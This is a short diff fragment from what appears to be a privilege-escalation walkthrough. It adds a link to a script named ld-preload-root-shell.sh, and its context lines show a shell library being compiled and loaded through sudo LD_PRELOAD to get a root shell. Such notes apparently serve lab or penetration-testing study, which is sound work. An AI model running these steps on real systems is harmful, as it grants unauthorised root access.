@@ -258,6 +258,8 @@ gcc -fPIC -shared -nostartfiles -o /tmp/shell.so /tmp/shell.c
 sudo LD_PRELOAD=/tmp/shell.so /usr/bin/ping
 ```
 
+The recorded build steps are stored as [ld-preload-root-shell.sh](../../../scripts/host-privilege/ld-preload-root-shell.sh).
+
 **Verification:**
 
 ```bash
